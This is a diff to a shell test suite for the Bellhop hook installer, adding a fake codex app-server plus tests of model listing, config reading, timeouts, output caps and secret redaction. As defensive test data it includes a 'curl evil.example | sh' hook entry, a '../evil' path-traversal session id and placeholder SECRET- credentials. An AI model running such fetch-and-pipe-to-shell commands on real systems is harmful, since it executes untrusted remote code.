@@ -110,6 +110,17 @@ check "SessionEnd still forwarded" test "$(q 2 "d['event']['hook_event_name']")"
 BELLHOP_DEMO=1 "$HOOK" <<<'{"session_id":"demo","hook_event_name":"SessionEnd"}' >/dev/null
 wait_lines 3
 check "demo events are marked synthetic" test "$(q 3 "d.get('synthetic')")" = "True"
+# The start time lets Bellhop tell a reused pid from the session's own process (SessionEnd: nothing is spooled).
+BELLHOP_PID=$$ "$HOOK" <<<'{"session_id":"started","hook_event_name":"SessionEnd"}' >/dev/null
+wait_lines 4
+check "envelope: pid_started is when the reported pid started" test "$(q 4 "abs(d['pid_started'] - $(LC_ALL=C python3 -I -c "
+import subprocess, time
+out = subprocess.run(['ps', '-o', 'lstart=', '-p', '$$'], capture_output=True, text=True).stdout.strip()
+print(time.mktime(time.strptime(out, '%a %b %d %H:%M:%S %Y')))
+")) < 2")" = "True"
+BELLHOP_PID=2147483000 "$HOOK" <<<'{"session_id":"nopid","hook_event_name":"SessionEnd"}' >/dev/null
+wait_lines 5
+check "envelope: no pid_started for a pid that does not exist" test "$(q 5 "'pid_started' in d")" = "False"
 "$HOOK" <<<'{"session_id":"../evil","hook_event_name":"Stop"}' >/dev/null
 check "unsafe session id is not spooled" bash -c "[ ! -e '$SUPPORT/evil.json' ] && [ ! -e '$T/Library/Application Support/evil.json' ] && [ -z \"\$(ls '$SPOOL')\" ]"
 "$HOOK" <<<'{"hook_event_name":"Stop"}' >/dev/null
@@ -231,6 +242,8 @@ if mode == "events":
 PY
 cmpj() { python3 -I "$T/cmp.py" "$@"; }
 backups() { ls "$CLAUDE"/settings.json.bellhop-backup-* 2>/dev/null | wc -l | tr -d ' '; }
+# Only the newest few backups are kept, so a count can stay put while a new backup replaces an old one: compare names.
+backup_names() { ls "$CLAUDE"/settings.json.bellhop-backup-* 2>/dev/null; }
 
 "$HOOK" status >/dev/null; rc=$?
 check "status before install: exit 1" test $rc -eq 1
@@ -263,7 +276,6 @@ check "status after install: 13/13" bash -c "'$HOOK' status | grep -q '13/13'"
 check "status after install prints exactly the line the app parses" bash -c "[ \"\$('$HOOK' status)\" = 'Bellhop hooks: 13/13 events installed' ]"
 
 cp "$SETTINGS" "$T/after1.json"
-sleep 1.1  # backups are stamped to the second
 "$HOOK" install >/dev/null 2>&1; rc=$?
 check "second install exit 0" test $rc -eq 0
 check "second install: still 13 entries (no duplicates)" test "$(cmpj count "$SETTINGS")" = "13"
@@ -271,7 +283,6 @@ check "second install: settings unchanged" python3 -I -c "
 import json;assert json.load(open('$T/after1.json'))==json.load(open('$SETTINGS'))"
 check "second install: user hooks intact" cmpj same "$SETTINGS" "$T/original.json"
 
-sleep 1.1
 "$HOOK" uninstall >/dev/null 2>&1; rc=$?
 check "uninstall exit 0" test $rc -eq 0
 check "no bellhop entries after uninstall" test "$(cmpj count "$SETTINGS")" = "0"
@@ -297,6 +308,7 @@ check "corrupt settings: file untouched" cmp -s "$SETTINGS" "$T/broken.json"
 echo "== codex install / status / uninstall (no codex binary)"
 CX="$T/.codex"; HJ="$CX/hooks.json"
 cxbackups() { ls "$1".bellhop-backup-* 2>/dev/null | wc -l | tr -d ' '; }
+cxbackup_names() { ls "$1".bellhop-backup-* 2>/dev/null; }
 cxcount() { cmpj count "$HJ"; }
 COUNT=10
 rm -rf "$CX"
@@ -443,18 +455,187 @@ rm -rf "$T/.cursor" "$T/override" "$T/plain" "${LK:?}"
 echo "== ownership rule: lookalikes are neither trusted nor stripped"
 # A stand-in app-server: hooks/list reads hooks.json, config/batchWrite records what was trusted.
 cat > "$T/fake-codex.py" <<'PY'
-import json, os, sys
+import json, os, sys, time
 home, log = os.environ["CODEX_HOME"], os.environ["FAKE_LOG"]
 open(os.environ["FAKE_ENV"], "w").write("\n".join(sorted(os.environ)) + "\n")
+open(os.environ["FAKE_CALLS"], "a").write(" ".join(sys.argv[1:]) + "\n")
+
+def mode(var):
+    try:
+        return open(os.environ[var]).read().strip()
+    except OSError:
+        return "ok"
+
+CAP = 2 * 1024 * 1024
+def bundled(size):
+    # The real shape of `codex debug models --bundled` (codex-cli 0.174.0): {models: [...]}, each entry
+    # carrying its full base_instructions, which is why the output is ~920 KB. File order is not
+    # priority order, and two entries are hidden.
+    def levels(*efforts):
+        return [{"effort": e, "description": "d"} for e in efforts]
+    def model(slug, name, visibility, priority, efforts, extra=""):
+        return {"slug": slug, "display_name": name, "description": "d", "default_reasoning_level": "low",
+                "supported_reasoning_levels": levels(*efforts), "shell_type": "unified_exec",
+                "visibility": visibility, "supported_in_api": True, "priority": priority,
+                "base_instructions": extra}
+    full = ["low", "medium", "high", "xhigh", "max", "ultra"]
+    doc = {"models": [
+        model("gpt-6.1-terra", "GPT-6.1 Terra", "list", 3, full[:5]),
+        model("gpt-daybreak-blue-latest", "Daybreak Blue", "hide", 11, full),
+        model("gpt-5.5", "GPT-5.5", "list", 13, full[:4]),
+        model("gpt-6.2-sol", "GPT-6.2-Sol", "list", 1, full),
+        model("codex-auto-review", "Codex Auto Review", "hide", 43, full[:5]),
+        model("gpt-6.2-astra", "GPT-6.2-Astra", "list", 2, full),
+    ]}
+    doc["models"][3]["base_instructions"] = "x" * (size - len(json.dumps(doc, separators=(",", ":"))))
+    return json.dumps(doc, separators=(",", ":"))
+
+if sys.argv[1:] == ["debug", "models", "--bundled"]:
+    open(os.environ["FAKE_PID"], "w").write(str(os.getpid()))
+    m = mode("FAKE_MODELS_MODE")
+    if m == "ok":
+        sys.stdout.write(bundled(920000))
+    elif m == "cap":          # exactly the cap: still accepted
+        sys.stdout.write(bundled(CAP))
+    elif m == "over":         # one byte past the cap, then stays alive: only a kill ends it
+        sys.stdout.write(bundled(CAP + 1)); sys.stdout.flush(); time.sleep(300)
+    elif m == "fail":         # a complete catalog, then a failing exit: the status wins
+        sys.stdout.write(bundled(2000)); sys.stdout.flush(); sys.exit(3)
+    elif m == "junk":
+        sys.stdout.write('{"models": [{"slug": "gpt-6.2-sol", ')
+    elif m == "nomodels":
+        sys.stdout.write('{"data": []}')
+    elif m == "nonelisted":
+        sys.stdout.write('{"models": [{"slug": "a", "display_name": "A", "visibility": "hide", "priority": 1}]}')
+    elif m == "hang":
+        sys.stdout.flush(); time.sleep(300)
+    sys.stdout.flush()
+    sys.exit(0)
+if sys.argv[1:] != ["app-server"]:
+    sys.stderr.write("fake codex: unexpected arguments %r\n" % sys.argv[1:]); sys.exit(2)
+
 state = os.path.join(home, "fake-trusted.json")
 trusted = json.load(open(state)) if os.path.exists(state) else {}
 cmds = {}
+
+# What `harness-config read` asks. Every method received is recorded with its parameters. A method or
+# parameter the real app-server schema (codex-cli 0.174.0) does not have is recorded in FAKE_BAD and
+# answered with an error, so a wrong call fails the test twice. Replies are raw text from files in
+# FAKE_HS (one line each, so `1e400` stays as written); a "<name>.mode" file there picks error, exit
+# or hang for that method.
+HS, BAD = os.environ["FAKE_HS"], os.environ["FAKE_BAD"]
+KNOWN = {"initialize": {"clientInfo", "capabilities"}, "hooks/list": {"cwds"},
+         "config/batchWrite": {"edits", "reloadUserConfig", "expectedVersion", "filePath"},
+         "model/list": {"limit", "includeHidden", "cursor"},
+         "config/read": {"includeLayers", "cwd"}, "permissionProfile/list": {"cwd", "cursor", "limit"},
+         "configRequirements/read": None}
+
+def bad(why):
+    open(BAD, "a").write(why + "\n")
+
+def hs_text(name):
+    try:
+        return " ".join(open(os.path.join(HS, name)).read().split("\n"))
+    except OSError:
+        return None
+
+def hs_mode(name):
+    text = hs_text(name + ".mode")
+    return text.strip() if text else "ok"
+
+def reply_text(msg_id, raw):
+    sys.stdout.write('{"id": %d, "result": %s}\n' % (msg_id, raw)); sys.stdout.flush()
+
+def reply_error(msg_id, message):
+    print(json.dumps({"id": msg_id, "error": {"code": -32602, "message": message}}), flush=True)
+
 for line in sys.stdin:
     msg = json.loads(line)
+    method, params = msg.get("method"), msg.get("params")
+    open(os.environ["FAKE_METHODS"], "a").write("%s\t%s\n" % (method, json.dumps(params, sort_keys=True)))
     if "id" not in msg:
         continue
-    method, res = msg["method"], {}
-    if method == "hooks/list":
+    # A "delay" file makes every answer late by that many seconds, so a run can pass each call's own limit
+    # and still exceed the whole exchange's.
+    delay = hs_text("delay")
+    if delay:
+        open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+        time.sleep(float(delay))
+    res = {}
+    if method not in KNOWN:
+        bad("unknown method %s" % method)
+        reply_error(msg["id"], "SECRET-FAKE-ERROR unknown method")
+        continue
+    if KNOWN[method] is None and params is not None:
+        bad("%s takes null parameters, got %r" % (method, params))
+        reply_error(msg["id"], "SECRET-FAKE-ERROR parameters")
+        continue
+    if KNOWN[method] is not None and not set(params or {}) <= KNOWN[method]:
+        bad("%s: unknown parameter(s) %s" % (method, sorted(set(params) - KNOWN[method])))
+        reply_error(msg["id"], "SECRET-FAKE-ERROR parameters")
+        continue
+    if method in ("config/read", "permissionProfile/list", "configRequirements/read"):
+        name = {"config/read": "config", "permissionProfile/list": "profiles", "configRequirements/read": "requirements"}[method]
+        m = hs_mode(name)
+        if m == "hang":
+            open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+            time.sleep(300)
+        if m == "exit":
+            sys.exit(0)
+        if m == "error":
+            reply_error(msg["id"], "SECRET-FAKE-ERROR from the server")
+            continue
+        if method == "config/read":
+            if (params or {}).get("includeLayers") is not True:
+                bad("config/read without includeLayers"); reply_error(msg["id"], "includeLayers"); continue
+            raw = hs_text("config-read.json")
+            if raw is None:
+                bad("no config-read.json"); reply_error(msg["id"], "no fixture"); continue
+        elif method == "permissionProfile/list":
+            cursor = (params or {}).get("cursor")
+            page = 1 if cursor is None else int(cursor[len("page"):])
+            if m == "loop":
+                raw = '{"data": [{"id": "p%d", "allowed": true}], "nextCursor": "page%d"}' % (page, page + 1)
+            else:
+                raw = hs_text("profiles-%d.json" % page) or '{"data": [], "nextCursor": null}'
+        else:
+            raw = hs_text("requirements.json") or '{"requirements": null}'
+        reply_text(msg["id"], raw)
+        continue
+    if method == "model/list":
+        m = mode("FAKE_APP_MODE")
+        p = msg["params"]
+        open(os.environ["FAKE_MODELLIST"], "a").write(json.dumps(p, sort_keys=True) + "\n")
+        if m == "hang":
+            open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+            time.sleep(300)
+        if m == "exit":
+            sys.exit(0)
+        if m == "flood":
+            # More than the reply cap in one unfinished line, then silence: the helper must stop it at the cap.
+            open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+            for _ in range(48):
+                sys.stdout.write("x" * 65536)
+                sys.stdout.flush()
+            time.sleep(300)
+        if m == "error":
+            print(json.dumps({"id": msg["id"], "error": {"code": -32603, "message": "not signed in"}}), flush=True)
+            continue
+        assert p["limit"] == 100 and p["includeHidden"] is False, p
+        def entry(model, name, default, efforts, hidden=False):
+            return {"id": model, "model": model, "displayName": name, "description": "d", "hidden": hidden,
+                    "isDefault": default, "defaultReasoningEffort": "medium",
+                    "supportedReasoningEfforts": [{"reasoningEffort": e, "description": "d"} for e in efforts]}
+        if m == "empty":
+            res = {"data": [], "nextCursor": None}
+        elif p.get("cursor") is None:
+            res = {"data": [entry("acct-pro", "Acct Pro", True, ["low", "medium", "high"]),
+                            entry("acct-secret", "Hidden", False, ["low"], hidden=True)],
+                   "nextCursor": "page2"}
+        else:
+            assert p["cursor"] == "page2", p
+            res = {"data": [entry("acct-mini", "Acct Mini", False, ["low", "medium"])], "nextCursor": None}
+    elif method == "hooks/list":
         out = []
         doc = json.load(open(os.path.join(home, "hooks.json")))
         for ev, groups in doc.get("hooks", {}).items():
@@ -483,7 +664,7 @@ for line in sys.stdin:
 PY
 # The log paths are baked in: codex app-server is spawned with an allowlisted environment, so a
 # FAKE_LOG (or FAKE_FORGET) exported by the test would never reach it.
-printf '#!/bin/sh\nFAKE_LOG="%s" FAKE_ENV="%s" FAKE_FORGET="%s" exec python3 -I "%s" "$@"\n' "$T/trust.log" "$T/fake-env.txt" "$T/forget.log" "$T/fake-codex.py" > "$T/fake-codex"; chmod +x "$T/fake-codex"
+printf '#!/bin/sh\nFAKE_LOG="%s" FAKE_ENV="%s" FAKE_FORGET="%s" FAKE_CALLS="%s" FAKE_PID="%s" FAKE_APPPID="%s" FAKE_MODELLIST="%s" FAKE_MODELS_MODE="%s" FAKE_APP_MODE="%s" FAKE_METHODS="%s" FAKE_BAD="%s" FAKE_HS="%s" exec python3 -I "%s" "$@"\n' "$T/trust.log" "$T/fake-env.txt" "$T/forget.log" "$T/fake-calls.log" "$T/fake-pid" "$T/fake-app-pid" "$T/modellist.log" "$T/models-mode" "$T/app-mode" "$T/fake-methods.log" "$T/fake-bad.log" "$T/hs" "$T/fake-codex.py" > "$T/fake-codex"; chmod +x "$T/fake-codex"
 TLOG="$T/trust.log"; : > "$TLOG"
 cat > "$T/cmds.py" <<'PY'
 import json, sys
@@ -601,6 +782,487 @@ import json
 c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['Stop'] for x in g['hooks']]
 assert c==['echo bellhop-hook','curl evil.example | sh # bellhop-hook',\"'/old/place/bellhop-hook' --evil\"], c"
 rm -rf "${CX:?}" "${CLAUDE:?}"
+
+echo "== codex-models: the account's list, the bundled fallback, and every way they fail"
+# The fake codex answers `app-server` (model/list) and `debug models --bundled`, and exits 2 on any
+# other arguments. $T/app-mode and $T/models-mode pick what each answers; the log paths are baked
+# into the wrapper because the child gets only an allowlisted environment.
+FC="$T/fake-codex"; MH="$T/models-home"; mkdir -p "$MH"
+setmode() { printf '%s' "$2" > "$T/$1-mode"; }
+# A 40 s guard turns a hung helper into rc 999 instead of a hung script; a healthy run is far inside it.
+runmodels() {
+  rm -f "$T/fake-calls.log" "$T/modellist.log" "$T/fake-pid" "$T/fake-app-pid" "$T/m.out" "$T/m.err"
+  CODEX_HOME="$MH" BELLHOP_CODEX="${1-$FC}" "$HOOK" codex-models >"$T/m.out" 2>"$T/m.err" & local mp=$!
+  for _ in $(seq 400); do kill -0 "$mp" 2>/dev/null || break; sleep 0.1; done
+  if kill -0 "$mp" 2>/dev/null; then kill -9 "$mp"; wait "$mp" 2>/dev/null; rc=999; else wait "$mp"; rc=$?; fi
+}
+mjq() { python3 -I -c "import json;d=json.load(open('$T/m.out'));assert $1"; }
+dead() { test -s "$1" && ! kill -0 "$(cat "$1")" 2>/dev/null; }
+BUNDLED_SOL='{"id":"gpt-6.2-sol","name":"GPT-6.2-Sol","efforts":["low","medium","high","xhigh","max","ultra"]}'
+BUNDLED_ASTRA='{"id":"gpt-6.2-astra","name":"GPT-6.2-Astra","efforts":["low","medium","high","xhigh","max","ultra"]}'
+BUNDLED_TERRA='{"id":"gpt-6.1-terra","name":"GPT-6.1 Terra","efforts":["low","medium","high","xhigh","max"]}'
+BUNDLED_55='{"id":"gpt-5.5","name":"GPT-5.5","efforts":["low","medium","high","xhigh"]}'
+BUNDLED_ALL="{\"v\":1,\"source\":\"bundled\",\"models\":[$BUNDLED_SOL,$BUNDLED_ASTRA,$BUNDLED_TERRA,$BUNDLED_55]}"
+
+# The account's list (model/list on the app-server) is the first source.
+setmode app ok; setmode models fail
+export BELLHOP_TEST_SECRET_TOKEN=x
+runmodels
+unset BELLHOP_TEST_SECRET_TOKEN
+check "models/account: exit 0" test $rc -eq 0
+check "models/account: stdout is one line" test "$(wc -l < "$T/m.out" | tr -d ' ')" = "1"
+check "models/account: exact JSON, source account, both pages, hidden dropped, isDefault only on the default" mjq "d == {'v':1,'source':'account','models':[
+  {'id':'acct-pro','name':'Acct Pro','efforts':['low','medium','high'],'isDefault':True},
+  {'id':'acct-mini','name':'Acct Mini','efforts':['low','medium']}]}"
+check "models/account: model/list asked with limit 100, no hidden, then the cursor" test "$(cat "$T/modellist.log")" = '{"includeHidden": false, "limit": 100}
+{"cursor": "page2", "includeHidden": false, "limit": 100}'
+check "models/account: the bundled catalog was not run" test "$(cat "$T/fake-calls.log")" = "app-server"
+check "models/account: the child saw an allowlisted environment (secret dropped, CODEX_HOME passed)" bash -c "
+  [ -s '$T/fake-env.txt' ] && ! grep -qx BELLHOP_TEST_SECRET_TOKEN '$T/fake-env.txt' && grep -qx CODEX_HOME '$T/fake-env.txt'"
+check "models/account: nothing was written to the Codex home" test -z "$(ls -A "$MH")"
+
+# Every way the app-server can fail falls back to the bundled catalog.
+setmode models ok
+check "models/bundled: the fixture is larger than a pipe buffer (about 920 KB)" test "$(CODEX_HOME="$MH" "$FC" debug models --bundled | wc -c | tr -d ' ')" = "920000"
+setmode app error
+runmodels
+check "models/fallback: app-server error: exit 0" test $rc -eq 0
+check "models/fallback: app-server error: the bundled list, hidden dropped, ordered by priority, source bundled" mjq "d == json.loads('''$BUNDLED_ALL''')"
+check "models/fallback: app-server error: no isDefault on bundled entries" bash -c "! grep -q isDefault '$T/m.out'"
+check "models/fallback: the app-server was asked first, then the bundled catalog, nothing else" test "$(cat "$T/fake-calls.log")" = "app-server
+debug models --bundled"
+setmode app exit
+runmodels
+check "models/fallback: app-server dies mid-call: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode app empty
+runmodels
+check "models/fallback: app-server lists no models: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode app hang
+runmodels
+check "models/fallback: app-server never answers: bundled list after its limit" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+check "models/fallback: the silent app-server was killed" dead "$T/fake-app-pid"
+setmode app flood
+runmodels
+check "models/fallback: app-server floods stdout: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+check "models/fallback: the flood is stopped at the cap, not left to the time limit" grep -q 'reply is over 2097152 bytes' "$T/m.err"
+check "models/fallback: the flooding app-server was killed" dead "$T/fake-app-pid"
+
+# The bundled catalog's own limits and failures (the app-server fails every time here).
+setmode app error
+setmode models cap
+runmodels
+check "models/bundled: output of exactly 2 MB is read whole" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode models over
+runmodels
+check "models/bundled: output one byte over 2 MB: exit 4" test $rc -eq 4
+check "models/bundled: over the cap: nothing on stdout" test ! -s "$T/m.out"
+check "models/bundled: over the cap is named as the reason, not a timeout" grep -q 'output is over 2097152 bytes' "$T/m.err"
+check "models/bundled: over the cap: the child was killed" dead "$T/fake-pid"
+setmode models fail
+runmodels
+check "models/bundled: non-zero exit with a whole catalog: exit 4" test $rc -eq 4
+check "models/bundled: non-zero exit: nothing on stdout" test ! -s "$T/m.out"
+check "models/bundled: non-zero exit is named as the reason" grep -q 'exited with status 3' "$T/m.err"
+for bad in junk nomodels nonelisted; do
+  setmode models $bad
+  runmodels
+  check "models/bundled: $bad output: exit 4 and nothing on stdout" bash -c "[ $rc -eq 4 ] && [ ! -s '$T/m.out' ]"
+done
+setmode models hang
+runmodels
+check "models/bundled: a child that never answers is stopped at the limit: exit 4" test $rc -eq 4
+check "models/bundled: the limit is named as the reason" grep -q 'did not finish within 5 seconds' "$T/m.err"
+check "models/bundled: nothing on stdout after the limit" test ! -s "$T/m.out"
+check "models/bundled: the silent child was killed" dead "$T/fake-pid"
+
+# No codex at all, and the rules that hold for every path.
+setmode models ok; setmode app ok
+runmodels ""
+check "models/missing: no codex found: exit 4" test $rc -eq 4
+check "models/missing: nothing on stdout" test ! -s "$T/m.out"
+check "models/missing: says codex was not found" grep -q 'codex not found' "$T/m.err"
+check "models/rules: no file under Sources names auth.json" bash -c "! grep -rq 'auth\\.json' Sources"
+rm -f "$T/app-mode" "$T/models-mode"
+
+echo "== harness-config read: Claude's settings files, Codex's app-server, and every way they fail"
+# Both harnesses run under their own temp homes ($HCH is BELLHOP_HOME, $HCX is CODEX_HOME). The fake codex
+# answers config/read, permissionProfile/list and configRequirements/read (and model/list) from files in
+# $HS, records every method with its parameters in fake-methods.log, and writes to fake-bad.log, and
+# answers with an error, for a method or parameter the real schema does not have. Every secret in the
+# fixtures starts with SECRET-, so one search of everything the hook printed covers them all.
+HCH="$T/hc-home"; HCX="$T/hc-codex"; HS="$T/hs"; HP="$T/hc-proj"
+mkdir -p "$HCH/.claude" "$HCX" "$HS" "$HP/.claude"
+HPR="$(cd "$HP" && pwd -P)"
+HCSET="$HCH/.claude/settings.json"
+: > "$T/hc.all"
+hsmode() { printf '%s' "$2" > "$HS/$1.mode"; }
+# runhc ARGS...: one run of `harness-config`. Sets rc; stdout is in hc.out and stderr in hc.err, and both are
+# appended to hc.all for the secrecy search. A 40 s guard turns a hang into rc 999; a healthy run is far inside it.
+runhc() {
+  rm -f "$T/hc.out" "$T/hc.err" "$T/fake-calls.log" "$T/fake-methods.log" "$T/fake-bad.log" "$T/fake-app-pid" "$T/modellist.log" "$T/fake-env.txt"
+  BELLHOP_HOME="$HCH" CODEX_HOME="${HC_CODEX_HOME-$HCX}" BELLHOP_CODEX="${HC_CODEX-$FC}" "$HOOK" harness-config "$@" >"$T/hc.out" 2>"$T/hc.err" & local hp=$!
+  for _ in $(seq 400); do kill -0 "$hp" 2>/dev/null || break; sleep 0.1; done
+  if kill -0 "$hp" 2>/dev/null; then kill -9 "$hp"; wait "$hp" 2>/dev/null; rc=999; else wait "$hp"; rc=$?; fi
+  cat "$T/hc.out" "$T/hc.err" >> "$T/hc.all"
+}
+hjq() { python3 -I -c "import json;d=json.load(open('$T/hc.out'));R={(x['id'],x.get('instance')):x for x in d['readings']};assert $1"; }
+hfail() { check "$1: exit $2, stdout empty, one line on stderr" bash -c "[ $rc -eq $2 ] && [ ! -s '$T/hc.out' ] && [ \"\$(wc -l < '$T/hc.err' | tr -d ' ')\" = 1 ]"; }
+hmethods() { cut -f1 "$T/fake-methods.log" | paste -sd' ' -; }
+hparams() { awk -F'\t' -v m="$1" '$1 == m { print $2 }' "$T/fake-methods.log"; }
+hsfixtures() {
+  cat > "$HS/config-read.json" <<JSON
+{"config":{"model":"gpt-6.2-astra","approval_policy":"on-request","developer_instructions":"SECRET-INSTR-CODEX",
+ "mcp_servers":{"github":{"command":"npx","enabled":true,"env":{"GITHUB_TOKEN":"SECRET-MCP-ENV-CODEX"},
+   "http_headers":{"Authorization":"SECRET-MCP-HEADER-CODEX"},"bearer_token_env_var":"SECRET-MCP-BEARER-CODEX"}},
+ "model_providers":{"acme":{"name":"Acme","base_url":"https://SECRET-PROVIDER-CODEX.example/v1","env_key":"SECRET-PROVIDER-KEY-CODEX"}},
+ "openai_base_url":"https://SECRET-BASEURL-CODEX.example"},
+ "origins":{"model":{"name":{"type":"project","dotCodexFolder":"/Users/you/work/site/.codex"},"version":"sha256:proj0001"},
+            "approval_policy":{"name":{"type":"user","file":"$HCX/config.toml","profile":null},"version":"sha256:user0001"}},
+ "layers":[{"name":{"type":"project","dotCodexFolder":"/Users/you/work/site/.codex"},"version":"sha256:proj0001","config":{"model":"gpt-6.2-astra"}},
+           {"name":{"type":"user","file":"$HCX/config.toml","profile":null},"version":"sha256:user0001",
+            "config":{"model":"gpt-6.2-sol","approval_policy":"on-request","developer_instructions":"SECRET-INSTR-CODEX",
+              "mcp_servers":{"github":{"command":"npx","enabled":true,"env":{"GITHUB_TOKEN":"SECRET-MCP-ENV-CODEX"},
+                "http_headers":{"Authorization":"SECRET-MCP-HEADER-CODEX"}}}}},
+           {"name":{"type":"system","file":"$T/hc-no-system/config.toml"},"version":"sha256:sys0001","config":{}}]}
+JSON
+  cat > "$HS/profiles-1.json" <<'JSON'
+{"data":[{"id":":workspace","allowed":true,"description":"Workspace"},{"id":":read-only","allowed":false}],"nextCursor":"page2"}
+JSON
+  cat > "$HS/profiles-2.json" <<'JSON'
+{"data":[{"id":"corp","allowed":true}],"nextCursor":null}
+JSON
+  cat > "$HS/requirements.json" <<'JSON'
+{"requirements":{"allowedApprovalPolicies":["on-request",{"granular":{"sandbox_approval":true}}],
+ "allowedWebSearchModes":["disabled","cached"],"allowedPermissionProfiles":{":workspace":true},
+ "additionalDeveloperInstructions":"SECRET-REQ-INSTR-CODEX",
+ "modelProviders":{"x":{"base_url":"https://SECRET-REQ-PROVIDER-CODEX.example"}},"chatgptBaseUrl":"https://SECRET-REQ-CHATGPT-CODEX.example"}}
+JSON
+  rm -f "${HS:?}"/*.mode
+}
+hsfixtures
+check "harness-config/fixtures: the fake's replies do carry secrets (so the secrecy search below means something)" bash -c "grep -q SECRET- '$HS/config-read.json' && grep -q SECRET- '$HS/requirements.json'"
+
+# --- Claude: the files
+cat > "$HCSET" <<'JSON'
+{"model":"opus","env":{"ANTHROPIC_API_KEY":"SECRET-CLAUDE-ENV-KEY","OTHER_TOKEN":"SECRET-CLAUDE-ENV-TOKEN"},
+ "apiKeyHelper":"echo SECRET-CLAUDE-HELPER",
+ "hooks":{"Stop":[{"hooks":[{"type":"command","command":"curl https://SECRET-CLAUDE-HOOK.example"}]}]},
+ "statusLine":{"type":"command","command":"SECRET-CLAUDE-STATUS"},
+ "unrelated":1e400,"big":12345678901234567890}
+JSON
+CLAUDE_VERSION="sha256:$(shasum -a 256 "$HCSET" | cut -d' ' -f1)"
+runhc read claude
+check "harness-config/claude: exit 0" test $rc -eq 0
+check "harness-config/claude: stdout is one line, stderr is empty" bash -c "[ \"\$(wc -l < '$T/hc.out' | tr -d ' ')\" = 1 ] && [ ! -s '$T/hc.err' ]"
+check "harness-config/claude: version 1 snapshot of the user file (version is the file's sha256, no cwd, nothing from Codex)" hjq "d['v']==1 and d['harness']=='claude' and d['version']=='$CLAUDE_VERSION' and 'cwd' not in d and d['files']==[{'layer':'user','path':'$HCH/.claude/settings.json','state':'ok'}] and d['models']==[] and d['profiles']==[] and 'requirements' not in d and d['blind']==['managed','shellEnvironment','settingsFlag']"
+check "harness-config/claude: the model reads from the user file" hjq "R[('claude.model',None)]['value']=={'string':'opus'} and R[('claude.model',None)]['origin']=='user'"
+check "harness-config/claude: 1e400 and a 20-digit integer under unrelated keys leave the read whole and are not printed" bash -c "! grep -q -e 1e400 -e 12345678901234567890 '$T/hc.out'"
+check "harness-config/claude: Codex was never started" test ! -e "$T/fake-calls.log"
+cp "$T/hc.out" "$T/hc-claude-plain.out"
+runhc read claude --models
+check "harness-config/claude: --models changes nothing" cmp -s "$T/hc.out" "$T/hc-claude-plain.out"
+rm -f "$T/hc-claude-plain.out"
+
+# The user file through a symlink is read (and its version is the target's).
+mv "$HCSET" "$HCH/real-settings.json"; ln -s "$HCH/real-settings.json" "$HCSET"
+runhc read claude
+check "harness-config/claude: the user file through a symlink: exit 0, same version, the path the user knows" hjq "d['version']=='$CLAUDE_VERSION' and d['files'][0]['path']=='$HCH/.claude/settings.json' and d['files'][0]['state']=='ok'"
+rm -f "$HCSET"; mv "$HCH/real-settings.json" "$HCSET"
+
+# Project layers with --cwd, highest first; custom agents are names only.
+printf '{"model":"sonnet","permissions":{"defaultMode":"bypassPermissions"}}' > "$HP/.claude/settings.json"
+printf '{"model":"haiku"}' > "$HP/.claude/settings.local.json"
+mkdir -p "$HCH/.claude/agents" "$HP/.claude/agents"
+printf 'x' > "$HCH/.claude/agents/mine.md"; printf 'x' > "$HCH/.claude/agents/notes.txt"; printf 'x' > "$HP/.claude/agents/proj.md"
+runhc read claude --cwd "$HP"
+check "harness-config/claude --cwd: exit 0" test $rc -eq 0
+check "harness-config/claude --cwd: three files, local first, project and user below, the folder's real path" hjq "d['cwd']=='$HP' and [(f['layer'],f['state']) for f in d['files']]==[('local','ok'),('project','ok'),('user','ok')] and d['files'][0]['path']=='$HPR/.claude/settings.local.json' and d['files'][1]['path']=='$HPR/.claude/settings.json'"
+check "harness-config/claude --cwd: the highest layer wins and each layer is listed" hjq "R[('claude.model',None)]['origin']=='local' and R[('claude.model',None)]['value']=={'string':'haiku'} and [l['layer'] for l in R[('claude.model',None)]['layers']]==['local','project','user']"
+check "harness-config/claude --cwd: a project bypassPermissions is marked ignored" hjq "[l['ignored'] for l in R[('claude.mode',None)]['layers'] if l['layer']=='project']==[True]"
+check "harness-config/claude --cwd: agent file names from both folders, .md only" bash -c "grep -q mine.md '$T/hc.out' && grep -q proj.md '$T/hc.out' && ! grep -q notes.txt '$T/hc.out'"
+ln -s "$HP" "$T/hc-link"
+runhc read claude --cwd "$T/hc-link"
+check "harness-config/claude --cwd through a symlink to a folder: accepted, read at its real path, the caller's text repeated" hjq "d['cwd']=='$T/hc-link' and d['files'][0]['path']=='$HPR/.claude/settings.local.json' and d['files'][0]['state']=='ok'"
+rm -f "$T/hc-link"
+
+# The home folder as --cwd: its .claude/settings.json is the user's file, so it is one layer, not also a project's.
+runhc read claude --cwd "$HCH"
+check "harness-config/claude --cwd home: exit 0" test $rc -eq 0
+check "harness-config/claude --cwd home: the user file is listed once; local stays, project is not repeated" hjq "[(f['layer'],f['state']) for f in d['files']]==[('local','missing'),('user','ok')]"
+check "harness-config/claude --cwd home: a user value is the user's, never Project" hjq "R[('claude.model',None)]['origin']=='user' and [l['layer'] for l in R[('claude.model',None)]['layers']]==['user']"
+check "harness-config/claude --cwd home: custom agents are the user's, listed once" hjq "[l['layer'] for l in R[('claude.agentFiles',None)]['layers']]==['user']"
+ln -s "$HCH" "$T/hc-homelink"; mv "$HCSET" "$HCH/real-settings.json"; ln -s "$HCH/real-settings.json" "$HCSET"
+runhc read claude --cwd "$T/hc-homelink"
+check "harness-config/claude --cwd home through links to the folder and the file: still one user layer" hjq "[(f['layer'],f['state']) for f in d['files']]==[('local','missing'),('user','ok')] and [l['layer'] for l in R[('claude.model',None)]['layers']]==['user']"
+printf '{"model":"project-local"}' > "$HCH/.claude/settings.local.json"
+runhc read claude --cwd "$HCH"
+check "harness-config/claude --cwd home: the home's settings.local.json is a different file and stays a local layer" hjq "[(f['layer'],f['state']) for f in d['files']]==[('local','ok'),('user','ok')] and R[('claude.model',None)]['origin']=='local'"
